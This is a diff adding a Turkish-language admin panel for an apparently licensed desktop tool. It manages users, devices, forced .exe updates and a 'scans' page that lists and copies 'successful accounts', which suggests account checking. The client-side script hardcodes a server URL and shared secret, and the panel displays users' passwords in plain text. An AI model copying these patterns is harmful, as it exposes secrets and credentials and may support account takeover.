@@ -1,0 +1,2129 @@
+<!DOCTYPE html>
+<html lang="tr">
+
+<head>
+  <meta charset="UTF-8">
+  <title>Admin Panel</title>
+  <style>
+    @import url('https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;500;600&family=Syne:wght@600;700;800&display=swap');
+
+    :root {
+      --bg0: #060610;
+      --bg1: #0d0d1c;
+      --bg2: #13132a;
+      --bg3: #1a1a35;
+      --brd: #1e1e38;
+      --brd2: #2d2d55;
+      --acc: #7c6fff;
+      --acc2: #a89eff;
+      --accd: rgba(124, 111, 255, .08);
+      --grn: #00e676;
+      --red: #ff3d5a;
+      --yel: #ffcc00;
+      --blu: #4d9fff;
+      --ora: #ff8c42;
+      --txt: #ddddf5;
+      --txt2: #6868a0;
+      --txt3: #35355a;
+      --mono: 'JetBrains Mono', monospace;
+      --sans: 'Syne', sans-serif;
+    }
+
+    *,
+    *::before,
+    *::after {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0
+    }
+
+    html,
+    body {
+      height: 100%;
+      overflow: hidden;
+      background: var(--bg0);
+      color: var(--txt);
+      font-family: var(--mono)
+    }
+
+    body::before {
+      content: '';
+      position: fixed;
+      inset: 0;
+      background-image: linear-gradient(rgba(124, 111, 255, .015) 1px, transparent 1px), linear-gradient(90deg, rgba(124, 111, 255, .015) 1px, transparent 1px);
+      background-size: 40px 40px;
+      pointer-events: none
+    }
+
+    .app {
+      display: grid;
+      grid-template-columns: 220px 1fr;
+      grid-template-rows: 54px 1fr;
+      height: 100vh;
+      position: relative;
+      z-index: 1
+    }
+
+    /* TOPBAR */
+    .topbar {
+      grid-column: 1/-1;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      padding: 0 24px;
+      border-bottom: 1px solid var(--brd);
+      background: rgba(6, 6, 16, .98)
+    }
+
+    .logo {
+      font-family: var(--sans);
+      font-size: 15px;
+      font-weight: 800;
+      display: flex;
+      align-items: center;
+      gap: 9px
+    }
+
+    .logo-badge {
+      background: var(--accd);
+      border: 1px solid rgba(124, 111, 255, .3);
+      color: var(--acc);
+      font-size: 9px;
+      padding: 2px 8px;
+      border-radius: 4px;
+      font-weight: 600;
+      letter-spacing: .08em
+    }
+
+    .topbar-r {
+      display: flex;
+      align-items: center;
+      gap: 8px;
+      font-size: 10px;
+      color: var(--txt2)
+    }
+
+    .dot-pulse {
+      width: 6px;
+      height: 6px;
+      border-radius: 50%;
+      background: var(--grn);
+      box-shadow: 0 0 7px var(--grn);
+      animation: pulse 2s infinite
+    }
+
+    @keyframes pulse {
+
+      0%,
+      100% {
+        opacity: 1
+      }
+
+      50% {
+        opacity: .4
+      }
+    }
+
+    /* SIDEBAR */
+    .sidebar {
+      border-right: 1px solid var(--brd);
+      background: var(--bg1);
+      display: flex;
+      flex-direction: column;
+      padding: 14px 10px;
+      gap: 2px
+    }
+
+    .nav-btn {
+      display: flex;
+      align-items: center;
+      gap: 9px;
+      padding: 9px 12px;
+      border-radius: 8px;
+      cursor: pointer;
+      font-size: 12px;
+      color: var(--txt2);
+      transition: all .12s;
+      border: none;
+      background: transparent;
+      width: 100%;
+      text-align: left
+    }
+
+    .nav-btn:hover {
+      background: var(--bg2);
+      color: var(--txt)
+    }
+
+    .nav-btn.active {
+      background: var(--accd);
+      border: 1px solid rgba(124, 111, 255, .2);
+      color: var(--acc2)
+    }
+
+    .nav-btn .ni {
+      font-size: 15px;
+      width: 20px;
+      flex-shrink: 0
+    }
+
+    .sb-foot {
+      margin-top: auto;
+      padding: 12px;
+      font-size: 9px;
+      color: var(--txt3);
+      border-top: 1px solid var(--brd);
+      line-height: 2
+    }
+
+    /* CONTENT */
+    .content {
+      overflow-y: auto;
+      padding: 22px;
+      background: var(--bg0)
+    }
+
+    .content::-webkit-scrollbar {
+      width: 4px
+    }
+
+    .content::-webkit-scrollbar-thumb {
+      background: var(--brd2);
+      border-radius: 2px
+    }
+
+    .page {
+      display: none
+    }
+
+    .page.active {
+      display: block
+    }
+
+    /* BILEŞENLER */
+    .page-title {
+      font-family: var(--sans);
+      font-size: 18px;
+      font-weight: 700;
+      margin-bottom: 18px;
+      display: flex;
+      align-items: center;
+      gap: 10px
+    }
+
+    .page-title::before {
+      content: '';
+      width: 3px;
+      height: 20px;
+      background: var(--acc);
+      border-radius: 2px;
+      box-shadow: 0 0 8px var(--acc)
+    }
+
+    .stat-grid {
+      display: grid;
+      grid-template-columns: repeat(5, 1fr);
+      gap: 12px;
+      margin-bottom: 20px
+    }
+
+    .stat-card {
+      background: var(--bg1);
+      border: 1px solid var(--brd);
+      border-radius: 10px;
+      padding: 14px;
+      position: relative;
+      overflow: hidden
+    }
+
+    .stat-card::after {
+      content: '';
+      position: absolute;
+      bottom: 0;
+      left: 0;
+      right: 0;
+      height: 2px;
+      background: var(--c, var(--acc));
+      opacity: .7
+    }
+
+    .stat-card .slbl {
+      font-size: 9px;
+      text-transform: uppercase;
+      letter-spacing: .09em;
+      color: var(--txt3);
+      margin-bottom: 7px
+    }
+
+    .stat-card .snum {
+      font-family: var(--sans);
+      font-size: 26px;
+      font-weight: 700;
+      line-height: 1
+    }
+
+    .stat-card .ssub {
+      font-size: 9px;
+      color: var(--txt3);
+      margin-top: 4px
+    }
+
+    .panel {
+      background: var(--bg1);
+      border: 1px solid var(--brd);
+      border-radius: 10px;
+      overflow: hidden;
+      margin-bottom: 16px
+    }
+
+    .panel-head {
+      padding: 12px 18px;
+      border-bottom: 1px solid var(--brd);
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 10px
+    }
+
+    .panel-head h3 {
+      font-size: 12px;
+      font-weight: 600
+    }
+
+    .tbl {
+      width: 100%;
+      border-collapse: collapse
+    }
+
+    .tbl th {
+      padding: 9px 14px;
+      text-align: left;
+      font-size: 9px;
+      text-transform: uppercase;
+      letter-spacing: .1em;
+      color: var(--txt3);
+      background: var(--bg0);
+      border-bottom: 1px solid var(--brd)
+    }
+
+    .tbl td {
+      padding: 10px 14px;
+      font-size: 11px;
+      border-bottom: 1px solid var(--brd);
+      vertical-align: middle
+    }
+
+    .tbl tr:last-child td {
+      border-bottom: none
+    }
+
+    .tbl tr:hover td {
+      background: rgba(124, 111, 255, .03)
+    }
+
+    .badge {
+      display: inline-flex;
+      align-items: center;
+      gap: 3px;
+      padding: 2px 8px;
+      border-radius: 4px;
+      font-size: 9px;
+      font-weight: 700;
+      text-transform: uppercase;
+      letter-spacing: .04em
+    }
+
+    .b-grn {
+      color: var(--grn);
+      background: rgba(0, 230, 118, .08);
+      border: 1px solid rgba(0, 230, 118, .2)
+    }
+
+    .b-red {
+      color: var(--red);
+      background: rgba(255, 61, 90, .08);
+      border: 1px solid rgba(255, 61, 90, .2)
+    }
+
+    .b-yel {
+      color: var(--yel);
+      background: rgba(255, 204, 0, .08);
+      border: 1px solid rgba(255, 204, 0, .2)
+    }
+
+    .b-blu {
+      color: var(--blu);
+      background: rgba(77, 159, 255, .08);
+      border: 1px solid rgba(77, 159, 255, .2)
+    }
+
+    .b-acc {
+      color: var(--acc2);
+      background: var(--accd);
+      border: 1px solid rgba(124, 111, 255, .2)
+    }
+
+    .b-gray {
+      color: var(--txt3);
+      background: transparent;
+      border: 1px solid var(--brd)
+    }
+
+    .btn {
+      padding: 5px 12px;
+      border-radius: 5px;
+      font-family: var(--mono);
+      font-size: 10px;
+      font-weight: 600;
+      cursor: pointer;
+      border: 1px solid;
+      transition: all .13s
+    }
+
+    .btn-acc {
+      background: var(--accd);
+      border-color: rgba(124, 111, 255, .3);
+      color: var(--acc2)
+    }
+
+    .btn-acc:hover {
+      background: rgba(124, 111, 255, .15)
+    }
+
+    .btn-grn {
+      background: rgba(0, 230, 118, .07);
+      border-color: rgba(0, 230, 118, .25);
+      color: var(--grn)
+    }
+
+    .btn-grn:hover {
+      background: rgba(0, 230, 118, .14)
+    }
+
+    .btn-red {
+      background: rgba(255, 61, 90, .07);
+      border-color: rgba(255, 61, 90, .25);
+      color: var(--red)
+    }
+
+    .btn-red:hover {
+      background: rgba(255, 61, 90, .14)
+    }
+
+    .btn-yel {
+      background: rgba(255, 204, 0, .07);
+      border-color: rgba(255, 204, 0, .25);
+      color: var(--yel)
+    }
+
+    .btn-ghost {
+      background: var(--bg3);
+      border-color: var(--brd2);
+      color: var(--txt2)
+    }
+
+    .btn-ghost:hover {
+      color: var(--txt)
+    }
+
+    .srch {
+      display: flex;
+      align-items: center;
+      gap: 7px;
+      background: var(--bg0);
+      border: 1px solid var(--brd2);
+      border-radius: 6px;
+      padding: 5px 10px
+    }
+
+    .srch input {
+      background: none;
+      border: none;
+      outline: none;
+      color: var(--txt);
+      font-family: var(--mono);
+      font-size: 11px;
+      width: 150px
+    }
+
+    .srch input::placeholder {
+      color: var(--txt3)
+    }
+
+    /* MODAL */
+    .overlay {
+      position: fixed;
+      inset: 0;
+      background: rgba(0, 0, 0, .8);
+      display: none;
+      align-items: center;
+      justify-content: center;
+      z-index: 900;
+      backdrop-filter: blur(6px)
+    }
+
+    .overlay.open {
+      display: flex
+    }
+
+    .modal {
+      background: var(--bg2);
+      border: 1px solid var(--brd2);
+      border-radius: 14px;
+      padding: 26px;
+      width: 460px;
+      max-width: 95vw;
+      max-height: 88vh;
+      overflow-y: auto
+    }
+
+    .modal h3 {
+      font-size: 14px;
+      font-weight: 700;
+      margin-bottom: 18px;
+      font-family: var(--sans)
+    }
+
+    .fg {
+      margin-bottom: 12px
+    }
+
+    .fg label {
+      display: block;
+      font-size: 9px;
+      text-transform: uppercase;
+      letter-spacing: .09em;
+      color: var(--txt3);
+      margin-bottom: 5px
+    }
+
+    .fg input,
+    .fg select {
+      width: 100%;
+      background: var(--bg3);
+      border: 1px solid var(--brd2);
+      border-radius: 7px;
+      padding: 8px 11px;
+      color: var(--txt);
+      font-family: var(--mono);
+      font-size: 11px;
+      outline: none;
+      transition: border-color .12s
+    }
+
+    .fg input:focus,
+    .fg select:focus {
+      border-color: var(--acc)
+    }
+
+    .fg select option {
+      background: var(--bg3)
+    }
+
+    .row2 {
+      display: grid;
+      grid-template-columns: 1fr 1fr;
+      gap: 10px
+    }
+
+    .modal-foot {
+      display: flex;
+      gap: 8px;
+      justify-content: flex-end;
+      margin-top: 18px
+    }
+
+    /* CONFIRM */
+    .confirm-ov {
+      position: fixed;
+      inset: 0;
+      background: rgba(0, 0, 0, .85);
+      display: none;
+      align-items: center;
+      justify-content: center;
+      z-index: 999;
+      backdrop-filter: blur(8px)
+    }
+
+    .confirm-ov.open {
+      display: flex
+    }
+
+    .confirm-box {
+      background: var(--bg2);
+      border: 1px solid var(--brd2);
+      border-radius: 14px;
+      padding: 28px;
+      width: 360px;
+      text-align: center
+    }
+
+    .confirm-box .ci {
+      font-size: 36px;
+      margin-bottom: 12px
+    }
+
+    .confirm-box h4 {
+      font-size: 14px;
+      font-weight: 700;
+      margin-bottom: 8px
+    }
+
+    .confirm-box p {
+      font-size: 11px;
+      color: var(--txt2);
+      margin-bottom: 20px;
+      line-height: 1.6
+    }
+
+    .confirm-box .cbtns {
+      display: flex;
+      gap: 10px;
+      justify-content: center
+    }
+
+    .toast {
+      position: fixed;
+      bottom: 20px;
+      right: 20px;
+      background: var(--bg2);
+      border: 1px solid var(--brd2);
+      border-radius: 8px;
+      padding: 9px 14px;
+      font-size: 11px;
+      z-index: 9999;
+      opacity: 0;
+      transform: translateY(8px);
+      transition: all .2s;
+      pointer-events: none
+    }
+
+    .toast.show {
+      opacity: 1;
+      transform: none
+    }
+
+    .toast.ok {
+      border-color: rgba(0, 230, 118, .3);
+      color: var(--grn)
+    }
+
+    .toast.err {
+      border-color: rgba(255, 61, 90, .3);
+      color: var(--red)
+    }
+  </style>
+</head>
+
+<body>
+  <div class="app">
+    <!-- TOPBAR -->
+    <div class="topbar">
+      <div class="logo">
+        ⚡ ADMIN PANEL
+        <span class="logo-badge">OWNER</span>
+      </div>
+      <div class="topbar-r">
+        <div class="dot-pulse"></div>
+        <span id="topSaat">—</span>
+        <button class="btn btn-ghost" style="font-size:9px" onclick="tumYukle()">↻ Yenile</button>
+      </div>
+    </div>
+
+    <!-- SIDEBAR -->
+    <div class="sidebar">
+      <button class="nav-btn active" onclick="nav('dashboard',this)"><span class="ni">📊</span> Genel Bakış</button>
+      <button class="nav-btn" onclick="nav('bekleyenler',this)"><span class="ni">⏳</span> Bekleyenler <span
+          id="bekBadge"
+          style="margin-left:auto;background:var(--red);color:#fff;border-radius:10px;padding:1px 6px;font-size:9px;display:none">0</span></button>
+      <button class="nav-btn" onclick="nav('kullanicilar',this)"><span class="ni">👥</span> Kullanıcılar</button>
+      <button class="nav-btn" onclick="nav('cihazlar',this)"><span class="ni">💻</span> Cihazlar</button>
+      <button class="nav-btn" onclick="nav('taramalar',this)"><span class="ni">🔍</span> Taramalar</button>
+      <button class="nav-btn" onclick="nav('versiyon',this)"><span class="ni">🚀</span> Versiyon</button>
+      <button class="nav-btn" onclick="hcAyarAc()" style="margin-top:auto"><span class="ni">🌐</span> Sunucu
+        Ayarları</button>
+      <div class="sb-foot">Admin Panel v1.0<br>users_db.json + devices_db.json</div>
+    </div>
+
+    <!-- CONTENT -->
+    <div class="content">
+
+      <!-- DASHBOARD -->
+      <div class="page active" id="pg-dashboard">
+        <div class="page-title">Genel Bakış</div>
+        <div class="stat-grid">
+          <div class="stat-card" style="--c:var(--acc)">
+            <div class="slbl">Toplam Kullanıcı</div>
+            <div class="snum" id="dToplam">0</div>
+            <div class="ssub">Kayıtlı</div>
+          </div>
+          <div class="stat-card" style="--c:var(--grn)">
+            <div class="slbl">Aktif</div>
+            <div class="snum" id="dAktif">0</div>
+            <div class="ssub">Onaylı</div>
+          </div>
+          <div class="stat-card" style="--c:var(--yel)">
+            <div class="slbl">Bekleyen</div>
+            <div class="snum" id="dBekleyen">0</div>
+            <div class="ssub">Onay gerekli</div>
+          </div>
+          <div class="stat-card" style="--c:var(--red)">
+            <div class="slbl">Kilitli</div>
+            <div class="snum" id="dKilitli">0</div>
+            <div class="ssub">Engellenmiş</div>
+          </div>
+          <div class="stat-card" style="--c:var(--blu)">
+            <div class="slbl">Cihaz</div>
+            <div class="snum" id="dCihaz">0</div>
+            <div class="ssub">Kayıtlı</div>
+          </div>
+        </div>
+        <div class="panel">
+          <div class="panel-head">
+            <h3>Tüm Kullanıcılar — Özet</h3>
+          </div>
+          <table class="tbl">
+            <thead>
+              <tr>
+                <th>Kullanıcı</th>
+                <th>Site</th>
+                <th>Durum</th>
+                <th>Cihaz</th>
+                <th>Kalan Süre</th>
+                <th>Kayıt</th>
+              </tr>
+            </thead>
+            <tbody id="dashTbody"></tbody>
+          </table>
+        </div>
+      </div>
+
+      <!-- BEKLEYENLEr -->
+      <div class="page" id="pg-bekleyenler">
+        <div class="page-title">Onay Bekleyenler</div>
+        <div class="panel">
+          <div class="panel-head">
+            <h3>Yeni Kayıtlar</h3><button class="btn btn-ghost" onclick="tumYukle()">↻</button>
+          </div>
+          <table class="tbl">
+            <thead>
+              <tr>
+                <th>Kullanıcı</th>
+                <th>Site</th>
+                <th>Kayıt Tarihi</th>
+                <th>İşlemler</th>
+              </tr>
+            </thead>
+            <tbody id="bekTbody"></tbody>
+          </table>
+          <div id="bekEmpty" style="padding:30px;text-align:center;color:var(--txt3);display:none">✓ Bekleyen yok</div>
+        </div>
+      </div>
+
+      <!-- KULLANICILAR -->
+      <div class="page" id="pg-kullanicilar">
+        <div class="page-title">Kullanıcılar</div>
+        <div class="panel">
+          <div class="panel-head">
+            <h3>Tüm Kullanıcılar</h3>
+            <div class="srch"><span style="color:var(--txt3)">⌕</span><input id="kulSrch" placeholder="Kullanıcı ara..."
+                oninput="kulFilt()"></div>
+          </div>
+          <table class="tbl">
+            <thead>
+              <tr>
+                <th>Kullanıcı</th>
+                <th>Site</th>
+                <th>Durum</th>
+                <th>Cihaz</th>
+                <th>Süre</th>
+                <th>Şifre</th>
+                <th>İşlemler</th>
+              </tr>
+            </thead>
+            <tbody id="kulTbody"></tbody>
+          </table>
+        </div>
+      </div>
+
+      <!-- CİHAZLAR -->
+      <div class="page" id="pg-cihazlar">
+        <div class="page-title">Cihazlar</div>
+        <div class="stat-grid" id="cihazStatGrid" style="grid-template-columns:repeat(4,1fr)"></div>
+        <div class="panel">
+          <div class="panel-head">
+            <h3>Kayıtlı Cihazlar</h3>
+            <div class="srch"><span style="color:var(--txt3)">⌕</span><input id="cihSrch" placeholder="Cihaz ara..."
+                oninput="cihFilt()"></div>
+          </div>
+          <table class="tbl">
+            <thead>
+              <tr>
+                <th>Bilgisayar</th>
+                <th>MAC</th>
+                <th>Windows</th>
+                <th>Kullanıcı(lar)</th>
+                <th>İlk</th>
+                <th>Son</th>
+                <th style="text-align:center">Çalışma</th>
+                <th style="text-align:center">Üyelik Limiti</th>
+                <th>Durum</th>
+                <th>İşlem</th>
+              </tr>
+            </thead>
+            <tbody id="cihTbody"></tbody>
+          </table>
+          <div id="cihEmpty" style="padding:30px;text-align:center;color:var(--txt3);display:none">💻 Henüz kayıtlı
+            cihaz yok</div>
+        </div>
+      </div>
+
+      <!-- TARAMALAR SAYFASI -->
+      <div class="page" id="pg-taramalar">
+        <div class="page-title">Taramalar</div>
+        <div class="panel">
+          <div class="panel-head">
+            <h3>Tarama Sonuçları</h3>
+            <button class="btn btn-ghost" onclick="taramalariYukle()" style="font-size:11px">↻ Yenile</button>
+          </div>
+          <div id="taramaListesi" style="padding:8px"></div>
+        </div>
+        <!-- Başarılı hesaplar modal -->
+        <div class="overlay" id="ovBasarili" style="display:none">
+          <div class="modal" style="max-width:700px;width:95%">
+            <h3>✅ Başarılı Hesaplar</h3>
+            <div id="basariliKadi" style="font-size:11px;color:var(--txt3);margin-bottom:8px"></div>
+            <textarea id="basariliIcerik" readonly
+              style="width:100%;height:350px;background:#0a0a1a;border:1px solid var(--brd);color:#c8c8e8;font-family:monospace;font-size:11px;padding:10px;border-radius:6px;resize:vertical"></textarea>
+            <div class="btn-row" style="margin-top:12px">
+              <button class="btn btn-grn" onclick="basariliKopyala()">📋 Kopyala</button>
+              <button class="btn btn-ghost" onclick="kapat('ovBasarili')">Kapat</button>
+            </div>
+          </div>
+        </div>
+      </div>
+
+
+      <!-- VERSİYON YÖNETİMİ SAYFASI -->
+      <div class="page" id="pg-versiyon">
+        <div class="page-title">Versiyon Yönetimi</div>
+
+        <!-- Mevcut versiyon bilgisi -->
+        <div class="panel" style="margin-bottom:16px">
+          <div class="panel-head">
+            <h3>📦 Mevcut Versiyon Durumu</h3>
+            <button class="btn btn-ghost" onclick="versiyonBilgisiYukle()" style="font-size:11px">↻ Yenile</button>
+          </div>
+          <div style="padding:16px;display:grid;grid-template-columns:1fr 1fr 1fr;gap:12px">
+            <div style="background:var(--card2);border-radius:8px;padding:12px;text-align:center">
+              <div style="font-size:10px;color:var(--txt3);margin-bottom:6px">MEVCUT VERSİYON</div>
+              <div style="font-size:22px;font-weight:700;color:var(--acc)" id="vMevcut">—</div>
+            </div>
+            <div style="background:var(--card2);border-radius:8px;padding:12px;text-align:center">
+              <div style="font-size:10px;color:var(--txt3);margin-bottom:6px">İNDİRME DURUMU</div>
+              <div style="font-size:14px;font-weight:700" id="vIndir">—</div>
+            </div>
+            <div style="background:var(--card2);border-radius:8px;padding:12px;text-align:center">
+              <div style="font-size:10px;color:var(--txt3);margin-bottom:6px">ZORUNLU MU</div>
+              <div style="font-size:14px;font-weight:700" id="vZorunlu">—</div>
+            </div>
+          </div>
+          <div style="padding:0 16px 12px">
+            <div style="font-size:11px;color:var(--txt3);margin-bottom:4px">GÜNCELLEME NOTLARI</div>
+            <div style="font-size:12px;color:var(--txt2);background:var(--card2);border-radius:6px;padding:10px"
+              id="vNotlar">—</div>
+          </div>
+        </div>
+
+        <!-- Yeni versiyon yayınla -->
+        <div class="panel">
+          <div class="panel-head">
+            <h3>🚀 Yeni Versiyon Yayınla</h3>
+          </div>
+          <div style="padding:16px;display:flex;flex-direction:column;gap:12px">
+
+            <div class="fg">
+              <label>Versiyon Numarası <span style="color:var(--txt3);font-size:10px">(örn: 1.0.1)</span></label>
+              <input id="yVer" type="text" placeholder="1.0.1">
+            </div>
+
+            <!-- Exe yükleme -->
+            <div class="fg">
+              <label>Exe Dosyası Yükle <span style="color:var(--txt3);font-size:10px">(Sunucuya yükle — link
+                  gerekmez)</span></label>
+              <div style="display:flex;gap:8px;align-items:center">
+                <input type="file" id="exeDosya" accept=".exe"
+                  style="flex:1;background:var(--card2);border:1px solid var(--brd);color:var(--txt1);border-radius:6px;padding:6px;font-size:12px">
+                <button class="btn btn-grn" onclick="exeYukle()" id="exeYukleBtn"
+                  style="white-space:nowrap">Yukle</button>
+              </div>
+              <div id="exeYukleMsg" style="font-size:11px;margin-top:4px;display:none"></div>
+              <div id="exeProgressBar"
+                style="display:none;margin-top:6px;height:14px;background:var(--card2);border-radius:6px;overflow:hidden;border:1px solid var(--brd)">
+                <div id="exeProgressFill"
+                  style="height:100%;width:0%;background:var(--acc);transition:width .3s;display:flex;align-items:center;justify-content:center;font-size:9px;color:#fff;font-weight:700">
+                </div>
+              </div>
+              <!-- data/guncelleme.exe zaten varsa direkt kullan -->
+              <div
+                style="margin-top:8px;display:flex;gap:8px;align-items:center;background:var(--card2);border:1px solid var(--brd);border-radius:6px;padding:8px">
+                <span style="font-size:11px;color:var(--txt3);flex:1">📁 <strong
+                    style="color:var(--txt2)">data/guncelleme.exe</strong> dosyasını zaten koyduysanız direkt
+                  kullanın:</span>
+                <button class="btn btn-ghost" onclick="dataExeKullan()" id="dataExeBtn"
+                  style="white-space:nowrap;font-size:11px">✔ data/guncelleme.exe Kullan</button>
+                <a id="dataExeIndir" href="#" style="display:none" class="btn btn-grn" download>⬇ İndir</a>
+              </div>
+              <div id="dataExeMsg" style="font-size:11px;margin-top:4px;display:none"></div>
+            </div>
+
+            <div class="fg">
+              <label>Exe İndirme Linki <span style="color:var(--txt3);font-size:10px">(Yuklediysen bos birak, otomatik
+                  dolar)</span></label>
+              <input id="yUrl" type="text" placeholder="Sunucuya yuklersen bos birakabilirsin">
+            </div>
+
+            <div class="fg">
+              <label>Güncelleme Notları <span style="color:var(--txt3);font-size:10px">(kullanıcıya
+                  gösterilir)</span></label>
+              <textarea id="yNotlar" rows="3"
+                style="width:100%;background:var(--card2);border:1px solid var(--brd);color:var(--txt1);border-radius:6px;padding:8px;font-size:12px;resize:vertical"
+                placeholder="Bu sürümde: hata düzeltmeleri, yeni özellikler..."></textarea>
+            </div>
+
+            <div class="fg" style="flex-direction:row;align-items:center;gap:10px">
+              <input type="checkbox" id="yZorunlu" style="width:16px;height:16px;cursor:pointer">
+              <label for="yZorunlu" style="cursor:pointer;margin:0">Zorunlu Güncelleme <span
+                  style="color:var(--txt3);font-size:10px">(kullanıcı kabul etmezse uygulama kapanır)</span></label>
+            </div>
+
+            <div id="vErr" style="color:var(--red);font-size:12px;display:none"></div>
+            <div id="vOk" style="color:var(--grn);font-size:12px;display:none"></div>
+
+            <div style="display:flex;gap:8px">
+              <button class="btn btn-grn" id="yayinlaBtn" onclick="versiyonYayinla()" style="flex:1">Yayinla</button>
+              <button class="btn btn-ghost" onclick="versiyonBilgisiYukle()">↻ Mevcut Durumu Yükle</button>
+            </div>
+
+            <div style="background:var(--card2);border-radius:8px;padding:12px;font-size:11px;color:var(--txt3)">
+              <strong style="color:var(--yel)">📋 Google Drive Direkt Link Nasıl Alınır?</strong><br>
+              1. Drive'da dosyaya sağ tıkla → "Bağlantıyı paylaş"<br>
+              2. "Bağlantıya sahip herkes" seç<br>
+              3. Link: <code>https://drive.google.com/file/d/FILE_ID/view</code><br>
+              4. Direkt link: <code>https://drive.google.com/uc?export=download&id=FILE_ID</code><br><br>
+              <strong style="color:var(--yel)">📋 GitHub Releases Linki:</strong><br>
+              <code>https://github.com/KULLANICI/REPO/releases/download/v1.0.1/Setup.exe</code>
+            </div>
+
+          </div>
+        </div>
+
+        <!-- Güncelleme Yapanlar Logu -->
+        <div class="panel" style="margin-top:16px">
+          <div class="panel-head">
+            <h3>Güncelleme Yapan Kullanıcılar</h3>
+            <button class="btn btn-ghost" onclick="guncellemLogYukle()" style="font-size:11px">Yenile</button>
+          </div>
+          <div style="padding:8px">
+            <table style="width:100%;border-collapse:collapse;font-size:12px">
+              <thead>
+                <tr style="border-bottom:1px solid var(--brd);color:var(--txt3)">
+                  <th style="padding:8px;text-align:left">Kullanici</th>
+                  <th style="padding:8px;text-align:left">Eski</th>
+                  <th style="padding:8px;text-align:left">Yeni</th>
+                  <th style="padding:8px;text-align:left">Tarih / Saat</th>
+                </tr>
+              </thead>
+              <tbody id="guncelleLogBody">
+                <tr>
+                  <td colspan="4" style="padding:16px;text-align:center;color:var(--txt3)">Henuz kayit yok</td>
+                </tr>
+              </tbody>
+            </table>
+          </div>
+        </div>
+
+      </div>
+
+    </div><!-- /content -->
+  </div>
+
+  <!-- ONAY MODAL -->
+  <div class="overlay" id="ovOnay">
+    <div class="modal">
+      <h3>✅ Kullanıcı Onayla</h3>
+      <input type="hidden" id="onayKadi">
+      <div class="fg"><label>Kullanıcı</label><input id="onayKadiGoster" readonly></div>
+      <div class="row2">
+        <div class="fg"><label>Cihaz Sayısı</label><select id="onayMaxDev">
+            <option value="1">1 Cihaz</option>
+            <option value="2">2 Cihaz</option>
+            <option value="3">3 Cihaz</option>
+            <option value="5">5 Cihaz</option>
+          </select></div>
+        <div class="fg"><label>Süre (gün, 0=sonsuz)</label><input id="onayGun" type="number" value="30" min="0"></div>
+      </div>
+      <div class="modal-foot">
+        <button class="btn btn-ghost" onclick="kapat('ovOnay')">İptal</button>
+        <button class="btn btn-grn" onclick="onayKaydet()">✓ Onayla</button>
+      </div>
+    </div>
+  </div>
+
+  <!-- DÜZENLE MODAL -->
+  <!-- Max Kullanici Modal -->
+  <div class="overlay" id="ovMaxKul">
+    <div class="modal" style="max-width:360px">
+      <h3>💻 Cihaz Üyelik Limiti</h3>
+      <input type="hidden" id="maxKulMac">
+      <div class="fg">
+        <label>Cihaz</label>
+        <input id="maxKulCihaz" readonly>
+      </div>
+      <div class="fg">
+        <label>Max Üyelik Sayısı (0 = sınırsız)</label>
+        <input id="maxKulDeger" type="number" min="0" max="99" value="0">
+      </div>
+      <div class="modal-foot">
+        <button class="btn btn-ghost" onclick="kapat('ovMaxKul')">İptal</button>
+        <button class="btn btn-grn" onclick="maxKulKaydet()">✓ Kaydet</button>
+      </div>
+    </div>
+  </div>
+
+  <div class="overlay" id="ovDuzenle">
+    <div class="modal">
+      <h3>✏️ Kullanıcı Düzenle</h3>
+      <input type="hidden" id="duzKadi">
+      <div class="fg"><label>Kullanıcı</label><input id="duzKadiGoster" readonly></div>
+      <div class="fg">
+        <label>Mevcut Süre Sonu</label>
+        <input id="duzSureMevcut" readonly style="font-family:monospace;color:var(--acc)">
+      </div>
+      <div class="row2">
+        <div class="fg"><label>Cihaz Sayısı</label><select id="duzMaxDev">
+            <option value="1">1 Cihaz</option>
+            <option value="2">2 Cihaz</option>
+            <option value="3">3 Cihaz</option>
+            <option value="5">5 Cihaz</option>
+          </select></div>
+        <div class="fg">
+          <label>Süre Ayarı (gün)</label>
+          <div style="display:flex;gap:6px;align-items:center">
+            <input id="duzGun" type="number" value="0" min="0" style="flex:1">
+            <button type="button" onclick="duzSureAyarla(1)" title="Uzat"
+              style="padding:6px 10px;border-radius:6px;border:1px solid rgba(0,230,118,.3);background:rgba(0,230,118,.08);color:var(--grn);cursor:pointer;font-size:13px;font-weight:700">+</button>
+            <button type="button" onclick="duzSureAyarla(-1)" title="Düşür"
+              style="padding:6px 10px;border-radius:6px;border:1px solid rgba(255,61,90,.3);background:rgba(255,61,90,.08);color:var(--red);cursor:pointer;font-size:13px;font-weight:700">−</button>
+          </div>
+          <div id="duzSureOnizleme" style="font-size:10px;color:var(--txt3);margin-top:4px">—</div>
+        </div>
+      </div>
+      <div class="fg" style="margin-top:10px">
+        <label>🔑 Mevcut Şifre</label>
+        <input id="duzSifreMevcut" readonly style="font-family:monospace;letter-spacing:1px;color:#ffcc00">
+      </div>
+      <div class="fg">
+        <label>🔒 Yeni Şifre <span style="font-size:9px;opacity:.5;font-weight:400">(boş bırakılırsa
+            değişmez)</span></label>
+        <input id="duzSifreYeni" type="text" placeholder="Yeni şifre girin...">
+      </div>
+      <div class="modal-foot">
+        <button class="btn btn-ghost" onclick="kapat('ovDuzenle')">İptal</button>
+        <button class="btn btn-acc" onclick="duzKaydet()">Kaydet</button>
+      </div>
+    </div>
+  </div>
+
+  <!-- CONFIRM -->
+  <div class="confirm-ov" id="confirmOv">
+    <div class="confirm-box">
+      <div class="ci" id="confIco">⚠️</div>
+      <h4 id="confBaslik">Emin misiniz?</h4>
+      <p id="confMsg"></p>
+      <div class="cbtns">
+        <button class="btn btn-ghost" onclick="confCancel()">Vazgeç</button>
+        <button class="btn btn-red" id="confOkBtn" onclick="confOk()">Onayla</button>
+      </div>
+    </div>
+  </div>
+
+  <div class="toast" id="toast"></div>
+
+  <script>
+    // ══════════════════════════════════════
+    //  VERİ
+    // ══════════════════════════════════════
+    let DB = {}, DEVICES = {};
+    let DB_DEV = DEVICES; // cihaz engel için alias
+    let allKul = [], allCih = [];
+
+    // HC Sunucu config - localStorage'dan oku, yoksa default kullan
+    let HC_URL = localStorage.getItem('hc_url') || 'https://unrotative-housekeeperlike-bridgette.ngrok-free.dev';
+    let HC_SECRET = localStorage.getItem('hc_secret') || 'Deneme789BOTbot';
+
+    // ── API wrapper (hcGet/hcPost alias) ─────────────────────
+    async function api(path, method, body) {
+      if (!method || method === 'GET') return hcGet(path);
+      return hcPost(path, body);
+    }
+
+    // ── Railway API yardımcıları ──────────────────────────────
